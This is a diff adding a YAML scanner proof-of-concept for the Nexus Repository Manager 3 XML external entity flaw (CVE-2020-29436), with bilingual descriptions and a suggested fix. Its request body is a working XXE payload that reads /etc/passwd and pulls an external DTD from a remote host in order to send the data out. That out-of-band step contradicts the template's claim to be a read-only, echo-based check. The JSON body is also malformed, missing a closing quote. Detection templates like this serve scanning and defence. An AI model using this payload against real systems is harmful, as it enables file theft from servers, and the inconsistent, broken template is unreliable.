@@ -1,0 +1,74 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2869
+CVEId: CVE-2020-29436
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: PUT
+    Url: /service/rest/internal/ui/saml?_dc=1608107853558
+    Headers: |-
+      NX-ANTI-CSRF-TOKEN: 0.03162010377420388
+      Content-Type: application/json
+    PostData: '{"idpMetadata":"<?xml version=\"1.0\" encoding=\"utf-8\"?>\n\n<!DOCTYPE ANY [\n        <!ENTITY % file SYSTEM \"file:///etc/passwd\">\n        <!ENTITY % dtd SYSTEM \"http://10.211.55.2:8000/filen.dtd\">\n        %dtd;\n        %send;\n        ]>\n<ANY>xxe</ANY>","entityIdUri":"http://127.0.0.1:8081/service/rest/v1/security/saml/metadata}'
+    AdditionalParams: ""
+    Remark: 探测请求：XXE 实体读取 /etc/passwd
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: 'root:'
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-611
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - nexus
+Tags:
+  - xxe
+  - csrf
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Nexus-Repository-Manager-3-XML外部实体注入(CVE-2020-29436)
+    Description: |-
+      在 Nexus Repository Manager 3中存在XML外部实体注入（ XXE ）漏洞。该漏洞使具有NXRM中管理帐户的攻击者能够以一种方式配置系统，使他们可以查看文件系统上的文件，并与NXRM可以访问的任何后端或外部系统进行交互。攻击者必须在Repository Manager实例中具有管理级别的用户帐户才能以这种方式配置系统。
+      XXE 实体指向 file:///etc/passwd，响应命中 root: 即判定；只读探测。
+      XXE 不回显（需 OOB）或禁用外部实体时漏报。
+    Solution: 禁用 XML 外部实体（DTD/ENTITY）；升级解析库；对 XML 输入做过滤。
+    AffectedProducts: Nexus-Repository-Manager-3-XML外部实体注入(CVE-2020-29436)
+  en:
+    Name: Nexus-Repository-Manager XXE
+    Description: |-
+      XXE entity points at file:///etc/passwd; "root:" in the response confirms it. Read-only.
+      Misses for non-echoing XXE or disabled external entities.
+    Solution: Disable XML external entities (DTD/ENTITY); upgrade the parser library; filter XML input.
+    AffectedProducts: Nexus-Repository-Manager
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2020-29436
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
